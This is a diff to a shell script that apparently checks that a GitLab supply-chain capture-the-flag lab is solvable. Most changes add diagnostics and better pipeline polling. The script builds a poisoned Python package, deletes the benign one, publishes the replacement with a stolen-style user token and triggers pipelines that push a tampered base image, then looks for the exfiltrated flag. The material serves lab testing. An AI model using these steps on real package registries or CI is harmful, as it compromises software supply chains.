@@ -16,7 +16,9 @@
 #      and runs the `web` container with FLAG11 bound in.
 #   5. read prod's `web` container logs and assert the per-player Flag11 is there.
 #
-# Exit 0 = solvable. The flag itself is never printed (that is the answer the player submits).
+# Exit 0 = solvable. The flag itself is never printed (that is the answer the player submits). On any
+# failure the script prints a DIAGNOSTIC block to stderr (pipeline ids + statuses + job-trace tails +
+# a redacted web-log tail), which Isoloom surfaces, so a failing CI run says exactly where it stalled.
 set -u
 
 GITLAB="http://gitlab"
@@ -27,12 +29,49 @@ PYGRYPHON="pygryphon%2Fpygryphon"
 AWESOME="wonderland%2Fawesome-app"
 NESTOFGOLD="wonderland%2Fnest-of-gold"
 FLAG_FILE="${GY_FLAG_FILE:-/run/lab/secrets/flag11}"
-DEADLINE=$(( $(date +%s) + ${GY_DEADLINE:-960} ))
+DEADLINE=$(( $(date +%s) + ${GY_DEADLINE:-1500} ))
+
+# State the diagnostics report on (filled in as we go).
+PROJECTS_READY="no"
+PUBLISH_RESULT="not attempted"
+AID=""; ASTATUS="not triggered"
+NID=""; NSTATUS="not triggered"
+WEB_PRESENT="unknown"
 
 log()  { echo "gy-solve: $1" >&2; }
-fail() { echo "FAIL: $1" >&2; exit 1; }
 left() { [ "$(date +%s)" -lt "$DEADLINE" ]; }
 api()  { curl -s -m 20 --header "PRIVATE-TOKEN: $ROOT_TOKEN" "$@"; }
+
+# Last ~30 lines of each job's trace in a pipeline, with the flag redacted. Best-effort.
+trace_tail() {  # $1 project (url-encoded), $2 pipeline id
+  [ -n "$2" ] || return 0
+  jobs="$(api "$API/projects/$1/pipelines/$2/jobs" 2>/dev/null)"
+  echo "$jobs" | grep -oE '"id":[0-9]+|"name":"[^"]*"|"status":"[^"]*"' | sed 's/^/  /' >&2 || true
+  for jid in $(echo "$jobs" | grep -oE '"id":[0-9]+' | grep -oE '[0-9]+'); do
+    echo "  --- job $jid trace tail ---" >&2
+    api "$API/projects/$1/jobs/$jid/trace" 2>/dev/null \
+      | grep -vF -- "$EXPECTED" | tail -n 30 | sed 's/^/    /' >&2 || true
+  done
+}
+
+dump_diag() {
+  echo "gy-solve: ===== DIAGNOSTIC =====" >&2
+  echo "gy-solve: projects ready:   $PROJECTS_READY" >&2
+  echo "gy-solve: poison publish:   $PUBLISH_RESULT" >&2
+  echo "gy-solve: awesome-app:      id=${AID:-none} status=$ASTATUS" >&2
+  echo "gy-solve: nest-of-gold:     id=${NID:-none} status=$NSTATUS" >&2
+  WEB_PRESENT="$(docker --host=tcp://localhost:2376 ps -a --filter name=web --format '{{.Names}} {{.Status}}' 2>/dev/null)"
+  echo "gy-solve: prod web container: ${WEB_PRESENT:-<none>}" >&2
+  echo "gy-solve: --- awesome-app job traces ---" >&2
+  trace_tail "$AWESOME" "$AID"
+  echo "gy-solve: --- nest-of-gold job traces ---" >&2
+  trace_tail "$NESTOFGOLD" "$NID"
+  echo "gy-solve: --- prod web container logs (flag redacted) ---" >&2
+  docker --host=tcp://localhost:2376 logs web 2>&1 | grep -vF -- "$EXPECTED" | tail -n 40 | sed 's/^/    /' >&2 || true
+  echo "gy-solve: ===== END DIAGNOSTIC =====" >&2
+}
+
+fail() { echo "FAIL: $1" >&2; dump_diag; exit 1; }
 
 # Expected exfiltration = the staged per-player flag. Read it (never print it); dev placeholder if
 # the launcher mounted nothing.
@@ -41,7 +80,7 @@ if [ -s "$FLAG_FILE" ]; then
 else
   EXPECTED="gryphon-dev-flag-not-a-real-secret-0000"
 fi
-[ -n "$EXPECTED" ] || fail "the staged flag is empty"
+[ -n "$EXPECTED" ] || { echo "FAIL: the staged flag is empty" >&2; exit 1; }
 
 # --- tooling: prod is alpine (docker:dind). Add python+twine+curl; docker is already present ------
 command -v curl >/dev/null 2>&1 || apk add --no-cache curl >/dev/null 2>&1
@@ -61,6 +100,7 @@ until [ "$(api -o /dev/null -w '%{http_code}' "$API/projects/$AWESOME")" = "200"
    && [ "$(api -o /dev/null -w '%{http_code}' "$API/projects/$PYGRYPHON")" = "200" ]; do
   left || fail "GitLab/projects never became ready"; sleep 5
 done
+PROJECTS_READY="yes"
 
 # --- 2. build the poisoned pygryphon 1.0.13 (upstream's payload) ---------------------------------
 WORK="$(mktemp -d)"; trap 'rm -rf "$WORK"' EXIT
@@ -109,7 +149,8 @@ def hello(name):
     run('DOCKER_HOST=tcp://docker:2375 docker push gitlab:5050/wonderland/nest-of-gold/python:3.8')
     return "Hello, " + name
 EOF
-( cd "$PKG" && "$VENV/bin/python" -m build >/dev/null 2>&1 ) || fail "could not build the poisoned pygryphon"
+( cd "$PKG" && "$VENV/bin/python" -m build >"$WORK/build.log" 2>&1 ) \
+  || fail "could not build the poisoned pygryphon; build.log tail: $(tail -n 5 "$WORK/build.log" 2>/dev/null | tr '\n' '|')"
 
 # --- 3. as alice: delete the benign package, then publish the poisoned 1.0.13 --------------------
 PKG_ID="$(curl -s -m 20 --header "PRIVATE-TOKEN: $ALICE_TOKEN" "$API/projects/$PYGRYPHON/packages" \
@@ -117,32 +158,45 @@ PKG_ID="$(curl -s -m 20 --header "PRIVATE-TOKEN: $ALICE_TOKEN" "$API/projects/$P
 [ -n "$PKG_ID" ] && curl -s -m 20 --header "PRIVATE-TOKEN: $ALICE_TOKEN" -X DELETE \
           "$API/projects/$PYGRYPHON/packages/$PKG_ID" >/dev/null 2>&1
 log "publishing the poisoned pygryphon 1.0.13 as alice..."
-TWINE_NON_INTERACTIVE=1 "$VENV/bin/twine" upload \
-  --repository-url "$API/projects/$PYGRYPHON/packages/pypi" \
-  -u alice -p "$ALICE_TOKEN" "$PKG"/dist/* >/dev/null 2>&1 \
-  || fail "could not publish the poisoned pygryphon"
+if TWINE_NON_INTERACTIVE=1 "$VENV/bin/twine" upload \
+     --repository-url "$API/projects/$PYGRYPHON/packages/pypi" \
+     -u alice -p "$ALICE_TOKEN" "$PKG"/dist/* >"$WORK/twine.log" 2>&1; then
+  PUBLISH_RESULT="ok (deleted benign id=${PKG_ID:-none})"
+else
+  PUBLISH_RESULT="FAILED; twine.log tail: $(tail -n 5 "$WORK/twine.log" 2>/dev/null | tr '\n' '|')"
+  fail "could not publish the poisoned pygryphon"
+fi
 
 # --- 4+5. trigger awesome-app, then nest-of-gold, waiting for each -------------------------------
 # The create-pipeline response is {"id":<pipeline id>,...,"user":{"id":<user id>,...}}: take the
 # FIRST "id" (top-level pipeline id), not the greedy last one (the triggering user's id).
 trigger() { api -X POST "$API/projects/$1/pipeline?ref=main" | grep -oE '"id":[0-9]+' | head -n1 | grep -oE '[0-9]+'; }
+# Poll a pipeline to a terminal state. Echoes the final status; returns 0 only on success. Treats
+# success/failed/canceled/skipped/manual as terminal (so a skipped pipeline is reported, not looped).
 wait_pipeline() {  # $1 project, $2 pipeline id
+  last="unknown"
   while left; do
-    st="$(api "$API/projects/$1/pipelines/$2" | grep -oE '"status":"[a-z]+"' | head -n1 | cut -d'"' -f4)"
-    [ "$st" = "success" ] && return 0
-    [ "$st" = "failed" ] && return 1
+    last="$(api "$API/projects/$1/pipelines/$2" | grep -oE '"status":"[a-z]+"' | head -n1 | cut -d'"' -f4)"
+    case "$last" in
+      success)                      echo "$last"; return 0 ;;
+      failed|canceled|skipped|manual) echo "$last"; return 1 ;;
+    esac
     sleep 5
   done
-  return 1
+  echo "${last:-timeout}"; return 1
 }
 
 log "triggering the awesome-app pipeline (runs the poisoned dependency, pushes the base image)..."
-AID="$(trigger "$AWESOME")"; [ -n "$AID" ] || fail "could not trigger awesome-app"
-wait_pipeline "$AWESOME" "$AID" || log "awesome-app pipeline did not report success (continuing)"
+AID="$(trigger "$AWESOME")"; [ -n "$AID" ] || fail "could not trigger awesome-app (no pipeline id)"
+ASTATUS="$(wait_pipeline "$AWESOME" "$AID")" \
+  && log "awesome-app pipeline $AID: $ASTATUS" \
+  || log "awesome-app pipeline $AID did not succeed ($ASTATUS) (continuing)"
 sleep 5
 log "triggering the nest-of-gold pipeline (builds FROM the poisoned base image on prod)..."
-NID="$(trigger "$NESTOFGOLD")"; [ -n "$NID" ] || fail "could not trigger nest-of-gold"
-wait_pipeline "$NESTOFGOLD" "$NID" || log "nest-of-gold pipeline did not report success (continuing)"
+NID="$(trigger "$NESTOFGOLD")"; [ -n "$NID" ] || fail "could not trigger nest-of-gold (no pipeline id)"
+NSTATUS="$(wait_pipeline "$NESTOFGOLD" "$NID")" \
+  && log "nest-of-gold pipeline $NID: $NSTATUS" \
+  || log "nest-of-gold pipeline $NID did not succeed ($NSTATUS) (continuing)"
 
 # --- 6. assert Flag11 landed in prod's web container logs ----------------------------------------
 log "reading prod's web container logs for the exfiltrated flag..."
